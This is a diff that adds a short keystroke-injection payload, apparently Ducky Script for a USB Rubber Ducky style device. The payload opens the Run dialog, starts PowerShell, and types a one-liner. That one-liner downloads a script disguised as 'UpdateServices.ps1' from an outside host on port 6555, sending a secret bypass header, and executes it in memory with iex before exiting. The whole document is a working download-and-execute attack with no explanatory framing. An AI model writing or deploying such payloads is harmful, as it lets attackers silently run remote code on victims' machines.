@@ -1,0 +1,9 @@
+DELAY 1000
+GIU r
+DELAY 200
+STRING powershell
+ENTER
+DELAY 800
+STRING $u='http://Test.domain.com:6555/UpdateServices.ps1';$wc=New-Object Net.WebClient;$wc.Headers.Add('X-Bypass','7mpHAdTZzdOZlKtGpp2PyYzigI6B757qzlW49');iex($wc.DownloadString($u));Start-Sleep -s 2;exit
+DELAY 500
+ENTER
